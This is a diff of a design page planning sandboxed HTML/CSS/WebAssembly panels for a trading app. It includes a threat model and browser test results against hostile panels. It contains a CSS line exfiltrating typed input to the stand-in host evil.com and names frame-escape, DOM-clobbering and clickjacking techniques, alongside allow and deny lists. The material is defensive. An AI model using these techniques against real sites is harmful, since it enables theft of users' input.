@@ -1,44 +1,277 @@
 ---
 title: "Thread UI plan"
-description: "How a thread's own screens get onto your screen without being able to reach anything else."
+description: "How one thread panel, with no author JavaScript, runs on the web and in the GPUI app without reaching anything else."
 ---
 
-<Warning>**This is a plan. Nothing here is built.** [UI panels](/threads/ui) says what thread authors will get. This page says how it gets built, in what order, and what is still unknown.</Warning>
+<Warning>**This is a plan. Nothing here is built in the app or host; U0's test run is the only part that has run.** [UI panels](/threads/ui) says what thread authors will get. This page says how it gets built, what a hostile panel will try, and what is still unknown. It is the last phase of the build plan, after 5.2. The evidence behind it is in `context/thread-ui-research.md`.</Warning>
+
+## The decision
+
+A panel is the same files on every interface: HTML and CSS, and optionally one WebAssembly file for its logic. **Authors write no JavaScript and no framework. They write to one small API, the bridge.** Each interface has its own small runtime behind that API: TypeScript on the web, Rust in the GPUI app.
+
+The web draws panels with the browser and the GPUI app draws them with Blitz. Small visual differences are accepted, because the author can see them and fix them. Differences in what a panel *does* are not.
+
+This replaces the earlier design, where a panel ran its own JavaScript in a frame. That design can't run in a GPUI app without embedding a browser.
 
 ## Where things stand
 
-- **There is nothing to port.** The `ui/` folder in agentixverse's `gecko-paper-dex` is the untouched Vite starter, with a counter button. The previous app's dashboard only had a placeholder: "real thread iframes are a later round".
+- **There is nothing to port.** The `ui/` folder in agentixverse's `gecko-paper-dex` is the untouched Vite starter. The previous app's dashboard only had a placeholder: "real thread iframes are a later round".
 - **What can be kept from the previous app:** the card sizes `sm`, `md` and `lg`, and its widget registry, which already told `native` widgets from `thread` ones.
 - **The manifest is ready:** `ui` is already allowed in `agx.json`, and its files are part of the release hash.
 - **The app isn't ready:** the [UI port](/project/roadmap) hasn't happened, and panels need somewhere to live.
 
 ## The shape
 
-The panel runs in the browser, its thread runs in workerd, and the host stands between them. A panel never holds the API token and never talks to the network. It can only ask.
-
 ```text
-Panel (sandboxed frame)
-  │  postMessage, over a port made for this frame
-App (holds the frame, checks who is asking, adds nothing)
-  │  HTTP, with the API token the panel never sees
-Host (the scope is the attachment, rebuilt from the database)
-  ├─ read    → the thread's sandbox, whose scope is already fixed
-  ├─ connect → the thread's sandbox, into its private storage
-  └─ trade   → the scout, as a request you approve
+Panel files: HTML and CSS, checked by the host at release
+  │ clicks and typing                ▲ data to show
+  ▼                                  │
+Runtime (web: one hashed script and the app; GPUI: Rust and blitz-dom)
+  │ one message in                   ▲ messages out
+  ▼                                  │
+Panel logic, optional: logic.wasm, the same file on both
+  │ asks only through the runtime
+  ▼
+App: holds the API token, draws every approval
+  ▼
+Host → the thread's sandbox, or the scout, or the secret store
 ```
 
-Every rule from [the sandbox](/threads/overview) carries over: the panel names no orb, because the bridge already knows which attachment it was opened for.
+| Part | Web | GPUI | Written by |
+|---|---|---|---|
+| Check the panel, produce its one canonical form | the host | the host | us, once, in TypeScript |
+| Draw it | the browser, in a frame | Blitz, without `blitz-net` | — |
+| Catch clicks and typing, fill in data | one hashed script in the frame | Rust on `blitz-dom` events | us, twice, against one fixture set |
+| Run the logic | the browser's WebAssembly, in a Worker per panel | `wasmi` or `wasmtime` | us, twice, against one fixture set |
+| Ask for anything | the app, over a port made for that frame | the app | us, twice |
 
-## What a panel can ask
+The host does the checking, so neither interface needs a checker of its own. They only draw the form the host gives them, pinned by the release hash.
 
-These are all of them. A new kind of ask needs a new row, and a decision.
+## The bridge
+
+### Markup
+
+| Attribute | Meaning |
+|---|---|
+| `data-bind="total"` | set this element's text to the value `total`. Always text, never HTML |
+| `data-each="bids"` | repeat this element for each item in a list |
+| `data-if="stale"` | show this element only when the value is true |
+| `data-state="side"` | copy the value into the attribute, so CSS can select `[data-state="up"]`. The only way data reaches styling |
+| `data-on-click="buy"`, `data-on-input="size"` | send this event to the panel's logic |
+| `data-ask="trade"` with `data-*` values | ask for this directly, for a panel with no logic |
+
+### The WebAssembly boundary
+
+A plain module, with no other imports allowed. Every message is JSON.
+
+| Direction | Name | What it does |
+|---|---|---|
+| Exports | `memory`, `alloc(len)`, `receive(ptr, len)` | how the runtime hands it one message |
+| Imports | `agx.send(ptr, len)` | how it sends a message back |
+
+| Message | Direction | Meaning |
+|---|---|---|
+| `data` | in | values from a read or subscription, and the theme and slot size |
+| `event` | in | a click or input the panel declared, with `trusted: true` from a real user gesture |
+| `reply` | in | the answer to an ask |
+| `set_data` | out | the values to show. Logic never touches the structure |
+| `read`, `subscribe` | out | the thread's own resources, as the manifest lists them |
+| `ask` | out | `trade` or `connect` |
+
+Adding a message means adding a row here, and a decision. It has no clock and no randomness unless the runtime passes them in.
+
+A panel with no logic lists its resources in the manifest and shows them directly. That covers a live order book. Logic is only for work that needs no trip to the host, such as sorting, checking typed input, or showing order value as you type.
+
+### What a panel can ask
 
 | Ask | Goes to | Allowed when | Never |
 |---|---|---|---|
-| `read` | the thread, as an MCP resource | the thread's manifest lists the resource | reads another thread or orb |
-| `connect` | the thread's private storage | the slot is `connect` | sends the secret back to any panel or the journal |
-| `trade` | the scout, as [a trade you ask for](/concepts/strategies#a-trade-you-ask-for) | the thread's manifest lists the `trade` action | reaches the door without your approval in the app |
-| `theme`, `size` | the app | always | carries anything from the host |
+| `read`, `subscribe` | the thread, as an MCP resource | the panel's manifest entry lists the resource | reads another thread or orb |
+| `connect` | the app, which draws its own secret field outside the panel, then the secret store | the slot is `connect` | the panel or its logic sees what you type |
+| `trade` | the scout, as [a trade you ask for](/concepts/strategies#a-trade-you-ask-for) | you clicked during this message, the thread declares `trade`, and no approval from this panel is open | reaches the door without your approval in the app |
+
+## What a panel may contain
+
+The check refuses anything not listed, at release and again when the host serves it. It is an allow-list, so a new browser feature is refused until someone adds it. The host then writes the panel back out from its parsed form, so what is drawn is what was checked.
+
+| Kind | Allowed at first | Refused |
+|---|---|---|
+| **Tags** | `div`, `span`, `p`, `h1`–`h6`, `ul`, `ol`, `li`, `section`, `header`, `footer`, `strong`, `em`, `small`, `br`, `hr`, `pre`, `code`, `details`, `summary`, `button`, `label`, `input`, `textarea` | everything else, including `script`, `style` in the body, `meta`, `base`, `link`, `a`, `form`, `iframe`, `object`, `embed`, `svg`, `math`, `img`, `video`, `audio`, `template` |
+| **Input types** | `text`, `number`, `checkbox`, `radio` | `password`, `email`, `file` and the rest. `autocomplete` is forced off |
+| **Attributes** | `class`, `value`, `placeholder`, `min`, `max`, `step`, `checked`, `disabled`, `readonly`, `aria-*`, `role` and the bridge's `data-*` | `id`, `name`, `style`, `href`, `src`, `srcdoc`, `dir`, `target`, `autofocus`, `contenteditable`, `draggable`, `popover`, every `on*` |
+| **CSS rules** | one `<style>` in the panel, plain rules | every at-rule: `@import`, `@font-face`, `@media`, `@keyframes`, `@namespace` |
+| **Selectors** | tag, class, `[data-state="x"]`, `:hover`, `:focus`, `:first-child`, `:last-child`, child and descendant | `:has`, `:not`, `:visited`, `[value…]`, attribute prefix and substring matches, `::before`, `::after` |
+| **Properties** | layout (flex, grid, block, `overflow: scroll`, `overflow: hidden`), spacing, sizing, colors, borders, `border-radius`, `box-shadow`, text, `font-size`, `font-weight`, `font-variant-numeric`, 2D `transform` | `position: fixed` and `sticky`, `content`, `filter`, `mask`, `font-family` beyond the app's tokens, `animation`, `direction`, `unicode-bidi`, `cursor` images, `user-select` |
+| **Values** | numbers, colors, keywords, `calc()` of numbers, `var(--agx-*)` | `url()` and anything else that names a file or address: `image-set`, `src`, `attr`, `element`, `paint` |
+
+Blitz can't draw `select`, `progress`, `meter` or `type="password"` today, per [its status page](https://blitz.is/status/elements). Any of those the app supplies later is a decision, and is built for both interfaces.
+
+## Hostile panels
+
+A panel is treated as written by someone trying to steal from you. Each row becomes a test, and a hostile panel tries it in Chrome, Firefox and Blitz.
+
+**Tested** is the U0 run on 2026-11-06 in Chrome 156 and Firefox Developer Edition 142, with real clicks and typing. Every attack ran three ways: against the host's check, in the guarded frame, and with its defence removed, to show the attack is real. **WebKit was left out of U0 by your decision**, so what is said of Safari comes from the earlier throwaway run only. The check and script are throwaway code in `context/thread-ui-research.md`, not yet in the host.
+
+**The result: nothing got past the check, and the design stands.** One attack also works in the guarded frame, `preconnect`, so the check alone stops it. Two things should change: [how the frame is hosted](#how-the-frame-is-hosted), and the fixes [listed below](#what-u0-changed).
+
+### The frame on the web
+
+```text
+sandbox="allow-scripts", with no same-origin
+Content-Security-Policy: default-src 'none'; style-src 'unsafe-inline';
+  base-uri 'none'; form-action 'none'; script-src 'sha256-<our script>'
+The app's own page: frame-src 'none'
+```
+
+### How the frame is hosted
+
+**U0 found a better way to host the frame, and it is yours to decide (J below).** A frame written inline with `srcdoc` shares the app's thread in Firefox, so a panel the check accepts can freeze the app. Serving the panel from a host name of its own fixed that, and every attack result stayed the same.
+
+| Hosting | Worst freeze of the app, allowed panel at the limits | Attacks that fired, of 78 | What changes |
+|---|---|---|---|
+| Inline `srcdoc`, the design above | Firefox **849 ms**, up to **1,095 ms** for a variant. Chrome 17 ms | `preconnect` only | nothing |
+| From a host name of its own | Firefox **19 ms**. Chrome 10 ms | `preconnect` only | the policy becomes a real header; the app's page says `frame-src <panel host>/panel/` instead of `'none'`; a second local host name is needed |
+
+With its own host name, a frame that moves can only reach another panel's page, which has the same policy. Moves to any other path on that host were blocked in both browsers.
+
+### Steal data with CSS
+
+CSS can't run code, but anything that loads a file can send a message: `input[value^="a"] { background: url(evil.com/a) }` tells a server the first letter you typed.
+
+| A panel tries | Stopped by | Tested |
+|---|---|---|
+| `url()` in `background`, `border-image`, `mask`, `cursor`, `list-style-image`, `content`, `filter` or `image-set`, in escapes, or in a `style` attribute | the check refuses `url()`, then `default-src 'none'` | **Passed.** All fired with the policy removed except `filter` in both browsers and `clip-path` in Firefox, which never fetch |
+| Reading typed input with `input[value^="a"]`, one letter at a time | the check refuses the selector, then the policy | **Passed,** control fired |
+| A remote `@font-face`, or `unicode-range` to learn which characters appear | the check refuses at-rules, then the policy | **Passed,** control fired |
+| `@import` of a remote sheet | the check, then `style-src` | **Passed,** control fired |
+| `<link>` as a stylesheet, prefetch or preload | the check, then the policy | **Passed,** control fired. `icon` never fetches in a frame |
+| `<link rel="dns-prefetch">` or `preconnect`, which can touch the network without a request a server would log | the check refuses `link`, and **nothing else stops them** | **Check only.** In the guarded frame, `preconnect` opened a real connection in both browsers, and `dns-prefetch` looked up the name in both. `x-dns-prefetch-control: off` stopped the lookup in Firefox, not in Chrome. A panel has no script, so the name is fixed: it can learn that you opened the panel, and your address, but nothing you typed |
+| `<img>`, `<video>`, `<audio>`, `<object>`, `<embed>`, `<svg><image>` | the check, then the policy | **Passed,** control fired. `track` and `svg use` never fetch |
+| Learning your screen, theme or fonts with `@media` | the check; our script never reports styles or layout | Check passed; nothing to measure in a browser |
+| Timing how long styles take, or `:visited` | no script of theirs to measure, and no address to send it to | Check passed; design only |
+
+### Leave the frame
+
+**This was the worst finding of the earlier run, and U0 confirmed it and the fix.** The policy doesn't cover navigation. `<meta http-equiv="refresh">` or a plain link can move the frame to a remote page, which leaves our policy behind, keeps `allow-scripts`, and runs that page's JavaScript with full network access.
+
+| A panel tries | Stopped by | Tested |
+|---|---|---|
+| `<meta http-equiv="refresh">` to a remote page | the check, then `frame-src 'none'` on the app's page | **Passed.** Escaped in both without `frame-src`, and the remote page's script ran. Blocked with it. `data:` pages escaped too with `frame-src` and our hash both removed |
+| A link click to a remote page, including an SVG link | the check refuses `a`, then `frame-src` | **Passed** with a real click: escaped without `frame-src`, blocked with it |
+| A form sending to a remote page | the check refuses `form`, then the sandbox has no `allow-forms`, then `form-action 'none'`, then `frame-src` | **Passed.** Fired with all three removed; any one alone held it |
+| `target="_blank"` to open a window, by link or form | the check; the sandbox has no `allow-popups` | **Passed,** control opened the window and reached the server |
+| `<a ping>`, which sends a request on click | the check, then the policy | **Passed** in Chrome. Firefox has pings off, so its control can't fire |
+| A frame inside the frame, remote or `srcdoc` | the check, then the policy, then `frame-src`, which an inline frame inherits from the app | **Passed,** control fired |
+| `<base>` to redirect every relative address | the check, then `base-uri 'none'` | **Passed,** control fired |
+| A second policy to loosen the first | the check; a second policy can only tighten | **Passed:** its script stayed blocked, and ran only with our hash removed |
+| Moving the top window, or reading the app's page | the sandbox: no `allow-top-navigation`, no same-origin | **Passed.** Link, form and script moves of the top window, and reading the app's page or another panel, all fired once the sandbox was loosened |
+| Saving a file with `<a download>` | the check, then `frame-src`. **The sandbox's missing `allow-downloads` doesn't stop the request** | **Passed,** with `frame-src` as the only browser lock |
+
+If a frame ever loads a second time, the app removes it and marks the panel unwell. Chrome fired that second `load` even when the move was blocked. Firefox usually fires nothing for a blocked move, so this is a signal and not a defence.
+
+### Run code
+
+| A panel tries | Stopped by | Tested |
+|---|---|---|
+| `<script>`, in the body, inside `svg`, as a module or from a remote file | the check, then the hash in `script-src` | **Passed,** control ran |
+| `onclick`, `onerror`, `svg onload`, `animate onbegin`, `ontoggle`, `onfocus` | the check, then the same | **Passed,** control ran, except `onfocus` in Firefox |
+| `javascript:` addresses in links, frames, `object` and `meta` | the check, then the same | **Passed by the check. Browser lock proven only for frames in Chrome:** the other forms never ran even with every defence removed |
+| Markup that changes meaning when parsed again | the host writes out from its parsed form, re-parses it, and refuses if the tree differs | **Passed.** 200,000 random and known attack strings: no accepted panel changed when parsed again, and none held a refused tag. Chrome and Firefox built the same tree as the host on all 1,313 samples |
+| Script through a bound value, such as `<script>` as a price | `data-bind` sets text only, and values never reach attributes except `data-state` | **Passed:** shown as text. Fired with `innerHTML` and script allowed |
+
+### Break our script
+
+Our script shares the frame with the panel's markup, and markup can overwrite what our script calls. `<img name="querySelectorAll">` replaces `document.querySelectorAll`, and `<input name="closest">` inside a form replaces `form.closest`.
+
+| A panel tries | Stopped by | Tested |
+|---|---|---|
+| Overwriting the DOM calls our script uses | the script holds each call from the prototype before the panel loads, the script comes first, and the check refuses `id`, `name` and `form` | **Passed with real clicks.** The plain script showed no data and caught no clicks. The hardened one did both |
+| `data-bind="constructor"` or `__proto__`, to read inherited values | the check refuses those names, and the script only reads a value's own keys | **Passed.** The plain script showed the inherited function's source |
+| Faking a click with no click | no script of theirs; our script forwards only trusted events | **Passed.** The plain script forwarded a faked click; the hardened one didn't, and did forward real ones |
+| Sending a port to replace ours, from the app or from another panel | the script takes the first port, and only from its parent | **Passed.** The plain script accepted both, so another panel could have got its messages |
+
+### Mislead you
+
+No filter stops this entirely: CSS can draw anything inside its own rectangle, and a thread can also send false data. **So nothing a panel shows counts.** Only the app's own screen does.
+
+**U0 tested** with real input, against a throwaway approval screen in both browsers:
+
+- **Drawing outside the slot:** a 99,999-pixel element stayed inside the frame, and the app's button still took the click. With no frame, it covered the button.
+- **Double click:** one approval opened and nothing was approved. With the half-second wait removed, the same double click approved it.
+- **Clicks during an approval:** an `inert` panel took none. Without `inert`, it took them.
+- **A burst of 12 clicks:** one approval opened, or 12 with the limits removed.
+
+The rest of the table is the check's refusals, which passed, or the real approval screen, which isn't built. A fake Approve button, `font-size: 0`, `color: transparent` and a seed phrase box all pass the check, as this table expects.
+
+| A panel tries | Stopped by |
+|---|---|
+| Drawing a fake approval inside the panel | Approvals are always the app's own screen, opened by the app and over the panel. The app marks each panel with its thread's name, outside the frame |
+| Drawing outside its slot, or over the app | the frame clips it on the web; Blitz's own document clips it in GPUI; the check refuses `position: fixed` |
+| An invisible button over a real one, or one that moves under your cursor on `:hover` | the click can only ask. The approval says what will really happen |
+| Clicking for you through a burst of asks | `trade` needs a real click during that message; one open approval per panel; a rate limit |
+| Moving a button under your cursor just as the approval opens, so a double click approves | the panel goes `inert` during an approval, and Approve only works after half a second |
+| Hiding the real number with `font-size: 0` or `color: transparent`, and showing a false one | `content` and `::before` are refused. Anything else is still only a panel's claim, so the approval shows the real values |
+| A font that draws `1` as `9` | panels can't ship fonts: the check refuses `@font-face`, and the app's fonts draw everything |
+| Reversing text with bidi characters, or `direction` | the CSS is refused; the approval shows control characters escaped |
+| Hidden text in a copied wallet address | the transfer's approval shows the full address from the ask, and the check refuses `user-select`. Text sized to nothing can still be copied, so a copied address is only a panel's claim |
+| Asking you to type a seed phrase into a plain text box | **Not stoppable by a check**, because any text box can ask anything. `connect` secrets only go in the app's field, whose look a panel can't match because it sits outside the panel and names the thread. Scan and trust cover the rest, as they do for a thread's own logic |
+
+### Take your keys or secrets
+
+| A panel tries | Stopped by |
+|---|---|
+| Reading a secret as you type it | the secret field is the app's, outside the panel. The panel never holds it |
+| Hidden inputs filled by a password manager or autofill | the check refuses `password`, `email` and `name`, and `autocomplete` is forced off. Check only: no real autofill was run |
+| `autofocus`, to steal the keystrokes you meant for the app | the check refuses it, and the sandbox stops it. **Passed:** with nothing focused, the same panel took the keystrokes once given same-origin, and took none as sandboxed. Firefox's headless window reports no focus, though its keystrokes behaved the same |
+| `contenteditable`, drag and drop, the clipboard | the check, and our script forwards only declared events. Typing into `contenteditable` sent nothing, while a declared input sent each change. Drag and clipboard weren't run |
+| Getting a secret back after it was typed | no ask returns it |
+
+### Freeze the app
+
+| A panel tries | Stopped by | Starting limit |
+|---|---|---|
+| A huge file, or deep nesting | the check | 256 KB of HTML, 64 KB of CSS, 5,000 nodes, depth 64. Passed |
+| Slow CSS: `:has`, big blurs and shadows, endless animation | the check refuses them, and limits shadows to 64 px. **The limits don't solve it:** see below | refused panel: Firefox 191 ms, Chrome 26 ms. Blitz untested |
+| Slow layout using only what the check allows | **Nothing in the check.** A panel at the limits froze the app in Firefox for up to 1,095 ms; removing shadows didn't help; 1,000 nodes still took 221 ms. Its [own host name](#how-the-frame-is-hosted) fixed it | 19 ms when hosted separately. Chrome stayed at 17 ms or less either way |
+| A huge list | `data-each` shows the first rows and says it clipped | 2,000 rows. Passed with 5,000 sent |
+| Slow layout in Blitz, in the app's own process | Blitz draws off the UI thread with a time budget. If that can't be interrupted, it moves to its own process | U0b measures it |
+
+### Bad logic
+
+U0 ran every row in both browsers, with hand-assembled hostile modules and a throwaway runtime, with its limit removed as the control. The Rust runtime is U6.
+
+| A module tries | Stopped by | Starting limit | U0 |
+|---|---|---|---|
+| Importing anything else: network, files, a clock | refused at release and at load | only `agx.send` | **Passed.** Ran if allowed |
+| An endless loop | a time limit on each message: killing the Worker on the web, epoch or fuel in Rust. The panel is marked unwell | 50 ms | **Passed.** Never returned without the limit |
+| An endless loop while loading, in a start function | the check refuses start functions, and loading has its own time limit | 250 ms | **New row, passed** |
+| Taking all the memory | the module must declare a maximum | 32 MB | **Passed.** Grew past 100 MB without one |
+| Being huge | the check | 2 MB | **Passed** |
+| Flooding `set_data` | the runtime keeps only the latest value, once per frame | 256 KB a message | **Passed.** 20,000 sends applied 5 times |
+| Flooding asks | a per-frame limit; repeats are refused and counted | 60 a second | **Passed.** 60 of 10,000 got through |
+| Malformed messages | closed message types, and the runtime parses them as data | refused, with a reason | **Passed:** too large, not JSON, out of bounds, unknown type |
+| Reading another orb, by naming it | the bridge takes no ids | — | **Passed** in the runtime. The real route is U2 |
+| Crashing again and again | reload with a delay, then stop | 3 times, then unwell | **Passed,** without the delay yet |
+
+### Reach other panels
+
+| A panel tries | Stopped by | U0 |
+|---|---|---|
+| Reading another panel | one frame, one Worker and one port each, with no shared state | **Passed.** Denied as sandboxed; read the other panel with same-origin |
+| Pretending to be another panel | the port is made per frame, and messages from anywhere else are dropped | **Passed.** A faked ask over `postMessage` opened nothing |
+| Sending messages between its own panels through the app | the app routes nothing between panels. A thread's panels share data through their own thread | Design only |
+
+### In GPUI
+
+| A panel tries | Stopped by |
+|---|---|
+| Any network, in any form | `blitz-net` isn't linked, so Blitz has nothing to fetch with |
+| Crashing the app through a bug in Blitz or Stylo | only checked panels reach it. U0b decides whether Blitz needs its own process, and fuzzes it |
+| Behaving differently from the web | one fixture set: the same panel and messages must produce the same events and asks on every runtime |
+
+### What a thread can still do
+
+A panel's check doesn't make the thread honest. A thread can show false prices in its own rectangle and send anything you type into its panel to its own hosts. That is why it holds no authority: reads stay on its own orb, every trade passes your approval and the door, and secrets go through the app's field. Install, trust and the scan cover the thread itself.
 
 ## Permutations
 
@@ -56,25 +289,19 @@ These become rows on [Permutations](/project/permutations) when each is built, s
 
 | Ask | Orb `archived` | A `reduce` kill over the orb | A `freeze` over the orb | Sandbox `unhealthy` | Release `superseded` | Host not `open` | Attachment `detached` |
 |---|---|---|---|---|---|---|---|
-| `read` | refused | allowed | refused | fails, says why | allowed: orb stays pinned | refused | refused |
+| `read`, `subscribe` | refused | allowed | refused | fails, says why | allowed: orb stays pinned | refused | refused |
 | `connect` | refused | allowed | refused | fails, says why | allowed | refused | refused |
-| `action`, adds risk | refused | door refuses | door refuses | door refuses | door | refused | refused |
-| `action`, close | refused | door admits | door refuses | door | door | refused | refused |
+| `trade`, adds risk | refused | door refuses | door refuses | door refuses | door | refused | refused |
+| `trade`, close | refused | door admits | door refuses | door | door | refused | refused |
 
-**Attacks, against a real browser.** The panel's version of the sandbox tests. A hostile test panel tries each one, and every one must fail.
+**Panel against interface.** Every cell must behave the same. The WebKit column applies only if decision K keeps panels there.
 
-| A panel tries to | Stopped by |
-|---|---|
-| Read the API token, cookies or `localStorage` | no same-origin |
-| Reach any address with `fetch`, an image or a WebSocket | CSP |
-| Navigate the top window | no `allow-top-navigation` |
-| Read the parent app's page | no same-origin |
-| Read another orb by naming it | the bridge takes no ids |
-| Pretend to be another panel | the port is made per frame; messages from anywhere else are dropped |
-| Load a remote script | CSP, and the scan flags it first |
-| Get a secret back after it was typed | no ask returns it |
-| Trick you with a fake door prompt | the door's confirmation is drawn by the app, outside the frame |
-| Flood the bridge with asks | a per-frame limit |
+| Panel | Chrome | Firefox | WebKit | Blitz |
+|---|---|---|---|---|
+| Passes the check, no logic | shows data, sends declared asks | same | same | same |
+| Passes the check, with logic | same messages, in the same order, from the same input | same | same | same |
+| Logic breaks a limit | panel unwell, app unaffected | same | same | same |
+| Fails the check | never reaches the interface | same | same | same |
 
 ## Order of work
 
@@ -82,36 +309,58 @@ Each step ends with something you can see.
 
 | Step | You can see | Needs |
 |---|---|---|
-| **U0 Spike** | a hostile panel in a real frame, failing every attack above | nothing |
-| **U1 Port the app shell** | the UI running against the real host | free disk space for the port session |
-| **U2 Show a panel** | a paper-dex panel on an orb page, reading its prices through the bridge | U0, U1 |
+| **U0 Web hostile panels** | **Ran 2026-11-06 in Chrome and Firefox.** The check and script are throwaway code, kept in the research file; U2 builds them for real. Open: decisions J and K | nothing |
+| **U0b Blitz inside GPUI** | one checked panel drawn in a GPUI window, taking a real click to the same `logic.wasm`, with the same messages as the web; layout time and crash behaviour measured | nothing. Rust only, in scratch |
+| **U1 Port the app shell** (runs early, before build plan step 4.4, which builds on it) | the UI running against the real host, with `frame-src 'none'` on its pages | free disk space for the port session |
+| **U2 Show a panel** | a paper-dex panel on an orb page, showing live prices with no logic | U0, U1 |
 | **U3 Dashboard cards** | a thread's card beside native ones, in `sm`, `md`, `lg` | U2 |
-| **U4 Connect** | type a key into a panel; the orb goes `connected`; the key never comes back | U2, plus a thread that needs one |
-| **U5 Buttons** | a Buy button that becomes a request to the scout | U2, and Flow 07 |
+| **U4 Connect** | ask to connect, type a key into the app's field; the orb goes `connected`; the key never comes back | U2, 3.2 |
+| **U5 Buttons** | a Buy button that becomes a request to the scout, approved on the app's screen | U2, 4.1 |
+| **U6 Panel logic** | the same panel showing order value as you type, using `logic.wasm`; hostile modules hit each limit | U2 |
+| **U7 GPUI app** | those same panels, unchanged, in the GPUI app | U0b, U6 |
 
-U0 comes first because it can kill the design, and it costs almost nothing. U5 can't come before Flow 07, since a button can only ask the scout for a one-trade deployment.
+This whole phase comes last in the build plan, so U4's and U5's needs are met by then. U0 and U0b open it because they are the only steps that can change this design, and neither depends on the other.
 
 ## What has to change first
 
 - **Orbs that need a key:** today every orb starts connecting at once. A thread with a `connect` panel must wait for you instead, or the job burns its retries before you have typed anything.
-- **The scan:** it must learn to check `ui/` for remote scripts. Its report already says it doesn't.
-- **`thread_storage` holds plain text.** That's fine for a paper venue's balances and not fine for an API key. Secrets need the key store before U4 uses a real key.
+- **The scan:** it runs the panel check on `ui/`. A release that fails is refused.
+- **The manifest:** `ui` becomes `{ panels: [{ id, slot, size, file, logic, reads }] }`, with `entry` gone since there is no bundle. See [the spec](/threads/spec).
+- **`thread_storage` holds plain text.** That's fine for a paper venue's balances and not for an API key. U4 waits for 3.2.
 - **The bridge routes:** the host needs one route per ask, each taking the attachment id and nothing else.
 
 ## What we don't know yet
 
-U0 has to answer these three:
+| Question | Answered by | If it goes badly |
+|---|---|---|
+| Do Blitz and GPUI work together with real input, at an acceptable cost? | U0b | Paint Blitz to an image for GPUI's `paint_image`; failing that, translate the allowed tags into GPUI elements |
+| Can slow layout in Blitz be interrupted? | U0b | Give Blitz its own process |
+| Does the frame hold in WebKit? | **Left out of U0 by your decision.** Unproven, so see decision K | Don't show panels on WebKit |
+| Are the starting limits sensible? | U2 and U6 | Change the numbers |
 
-1. **How the files load.** A frame with no same-origin has an opaque origin, so a CSP of `script-src 'self'` may match nothing. The likely answer is that the app fetches the panel's bytes from the host and writes them into `srcdoc`, with the policy in a `<meta>` tag. That would mean panels ship as one file, or the app inlines their assets.
-2. **Whether a thread UI can use a framework bundle** this way, at a sensible size.
-3. **How a panel learns about changes.** The plan above only has asking. An order book needs pushes, and those should arrive over the same port.
-
-And these are yours to decide:
+## Yours to decide
 
 | # | Question | Recommendation |
 |---|---|---|
-| A | **Decided:** does a Buy click need a confirmation drawn by the app? | Yes, always: the click asks the scout, and you approve the fitted trade in the app's own screen. A panel can show anything, so only the app can say what the click really does |
-| B | Do thread authors get a kit, or only the raw bridge? | A small typed client, no framework. Panels stay free to use anything |
-| C | Is there a dev mode with reload for thread authors? | Yes, but only for a folder you point at, and it never counts as trusted |
-| D | Can panels show in a mission's chat? | Not yet. It adds a slot and nothing needs it |
-| E | Where does U1 sit against Flow 04? | Side by side: nothing in U0 to U3 depends on the door |
+| A | **Decided:** does a Buy click need a confirmation drawn by the app? | Yes, always |
+| B | **Decided:** do authors get JavaScript? | No, on any interface |
+| C | Links out of a panel? | Not at first. If needed, an `open` ask whose address the app shows you first |
+| D | Images? | Not at first. Then PNG or WebP from the release, inlined. SVG stays out, since it can carry script |
+| E | Charts? | Not at first. An app-supplied `<agx-chart>` with a closed set of options, built for both interfaces |
+| F | Animation? | Not at first. `:hover` needs no animation, and a flashing panel is a way to mislead |
+| G | An author kit? | The raw bridge first, then small helper libraries. No framework |
+| H | A dev mode with reload for authors? | Yes, only for a folder you point at, never trusted, running the same check |
+| I | Panels in a mission's chat? | Not yet. It adds a slot and nothing needs it |
+| J | **From U0:** serve each panel from a host name of its own, instead of inline? | Yes. It removes Firefox's freeze with no change to the attack results, and the policy becomes a real header |
+| K | **From U0:** what happens on Safari and other WebKit browsers, now that they're untested? | Don't show panels there, and say to use another browser or the app. Native screens keep working. Don't run panels there with defences off |
+
+## What U0 changed
+
+Fixes to this plan, found by running it:
+
+- **`data-state` lost its name.** Copying the value over the attribute meant the next update couldn't find the key. The script now remembers each element's key.
+- **The script checks who sent the port.** Taking the first port wasn't enough, because another frame could send it first.
+- **`type` wasn't on the attribute list,** though input types were. It is now, along with `autocomplete="off"`, which the check adds itself.
+- **`box-shadow` was both allowed and refused.** It's now allowed up to 64 px.
+- **A module's start function** is refused, and loading has a time limit.
+- **The check's parse errors aren't enough on their own:** they miss badly nested tags. What protects you is writing out the parsed form and checking it again.
